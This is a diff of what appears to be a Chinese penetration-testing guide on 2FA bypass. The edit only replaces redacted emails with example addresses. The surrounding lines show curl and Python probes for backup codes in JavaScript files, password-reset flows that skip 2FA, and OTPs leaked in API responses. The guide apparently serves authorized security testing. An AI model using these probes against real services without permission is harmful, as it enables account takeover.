@@ -188,7 +188,7 @@ curl -s "https://授权站/js/app.js" | grep -oE '"backup[^"]*":[^,}]*'
 # 重置密码后是否直接登录（跳过 2FA）？
 # 1. 触发密码重置
 curl -s -X POST "https://授权站/api/password/forgot" \
- -d '{"email":"<EMAIL-REDACTED>"}'
+ -d '{"email":"user@example.com"}'
 
 # 2. 用控制的邮箱收重置链接，重置密码
 # 3. 用新密码登录，看是否需要 2FA
@@ -412,7 +412,7 @@ print(totp.now())
 # 任何"发送验证码"接口，检查响应
 curl -s -X POST "https://目标/api/Registration/SendAuthenticationEmail" \
   -H "Content-Type: application/json" \
-  -d '{"email":"<EMAIL-REDACTED>"}' | python3 -c "
+  -d '{"email":"user@example.com"}' | python3 -c "
 import sys, json, base64
 d = json.load(sys.stdin)
 print(json.dumps(d, indent=2, ensure_ascii=False))
@@ -447,7 +447,7 @@ HEADERS = {"Content-Type": "application/json"}
 
 # 注册/登录时触发
 r = requests.post(BASE + "api/Registration/SendAuthenticationEmail",
-    json={"email": "<EMAIL-REDACTED>"}, headers=HEADERS)
+    json={"email": "user@example.com"}, headers=HEADERS)
 data = json.loads(r.content.decode('utf-8-sig'))
 
 otp_raw = data.get("authKey") or data.get("otp") or data.get("code")
